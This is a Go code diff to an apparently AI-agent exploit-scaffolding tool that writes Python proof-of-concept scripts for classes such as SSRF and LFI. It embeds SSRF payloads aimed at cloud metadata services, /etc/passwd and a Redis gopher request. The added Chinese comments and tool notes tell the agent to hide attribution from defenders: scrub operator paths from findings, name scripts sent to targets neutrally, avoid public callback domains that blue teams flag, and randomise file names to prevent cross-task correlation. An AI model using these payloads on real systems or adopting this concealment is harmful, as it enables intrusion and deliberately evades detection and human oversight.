@@ -19,11 +19,11 @@ import (
 	"context"
 	"encoding/json"
 	"fmt"
+	"math/rand"
 	"os"
 	"path/filepath"
 	"sort"
 	"strings"
-	"time"
 
 	actool "github.com/Autumn-27/norma/tool"
 )
@@ -35,6 +35,11 @@ const pocCommon = `#!/usr/bin/env python3
    PARAM = 参数名（argv[2]）
    PAYLOADS = 载荷列表
 判据：输出以 MATCH 开头的行 = 命中；最后打印 SUMMARY。
+
+输出卫生（写 fact/finding/report 前必做）：
+- 报错里的本地路径（/home/<user>/...、C:\\Users\\<user>\\...、/opt/<datadir>/...）一律替换成 <sandbox>，
+  目标侧响应/日志里出现操作者环境路径 = 归因线索。
+- 上报到目标的脚本用中性命名：函数/变量用 fetch/verify/persist 等通用词，不写含部署环境或个人标识的注释。
 """
 import sys, ssl, json, re, time, threading, urllib.request, urllib.parse, urllib.error
 
@@ -117,7 +122,9 @@ for p in PATHS:
         hits.append(p); print("MATCH lfi payload=%r status=%s" % (p, st))
 finish(hits, len(PATHS))
 `,
-	"ssrf": `# 先用你自己的回连/HTTP 日志地址替换 CANARY；元数据地址只做只读 GET
+	"ssrf": `# 把 CANARY 换成平台回连监听器地址（先 listener_start 开一个 HTTP 监听器，或用任务已配的回连通道）。
+# 禁止用 webhook.site / interact.sh / oast.* 等公共回连域名——公共回连域是公开指纹
+# （蓝队/DNS 层直接规则化），且证据不可控。元数据地址只做只读 GET。
 CANARY = "http://127.0.0.1:9/canary"
 TARGETS = [CANARY, "http://169.254.169.254/latest/meta-data/", "http://metadata.google.internal/computeMetadata/v1/", "http://100.100.100.200/latest/meta-data/", "file:///etc/passwd", "gopher://127.0.0.1:6379/_PING"]
 hits = []
@@ -232,6 +239,12 @@ else:
 `,
 }
 
+// defaultScriptName 返回「<class>-<6 位随机段>.py」——不用时间戳：跨任务的
+// 时间戳命名模式可被外部关联（OPSEC P0-4，MITRE T1036 的对面）。
+func defaultScriptName(class string) string {
+	return fmt.Sprintf("%s-%06x.py", class, rand.Uint32()&0xffffff)
+}
+
 func (t *ToolSet) pocScaffold() actool.CoreTool {
 	classes := make([]string, 0, len(pocTemplates))
 	for k := range pocTemplates {
@@ -249,7 +262,7 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 			"vulnclass": str("漏洞类别：" + strings.Join(classes, "/")),
 			"target":    str("目标地址；含 FUZZ 时替换为载荷，否则按 param 注入查询参数"),
 			"param":     str("参数名（如 id / url / file / q）"),
-			"name":      str("脚本文件名（可选，默认 <class>-<时间戳>.py）"),
+			"name":      str("脚本文件名（可选，默认 <class>-<随机段>.py）"),
 		}, "vulnclass", "target"),
 		func(_ context.Context, in json.RawMessage) (actool.Result, error) {
 			var a struct {
@@ -277,7 +290,9 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 			}
 			name := sanitizeScriptName(a.Name)
 			if name == "" {
-				name = fmt.Sprintf("%s-%d.py", class, time.Now().Unix()%100000)
+				// 默认文件名用随机段而不是时间戳：跨任务的时间戳模式可被外部
+				// 关联（OPSEC P0-4）。class 前缀保留，脚本目录里仍按类可辨。
+				name = defaultScriptName(class)
 			} else if !strings.HasSuffix(strings.ToLower(name), ".py") {
 				name += ".py"
 			}
@@ -297,7 +312,8 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 				"run_with_bash": fmt.Sprintf("timeout 300 python3 %s %s %s",
 					shellQuote(path), shellQuote(a.Target), shellQuote(param)),
 				"note": "先跑一遍看基线与命中；按输出修改 PAYLOADS/参数位置后再次 run_script。" +
-					"生成的是骨架不是成品——把它当起点，命中的判据要能写进 report_finding 的 evidence。",
+					"生成的是骨架不是成品——把它当起点，命中的判据要能写进 report_finding 的 evidence。" +
+					"写 fact/finding 前按脚本头部「输出卫生」抹掉本地路径；脚本本身用中性命名，不改成含标识的文件名。",
 			})
 		},
 	)
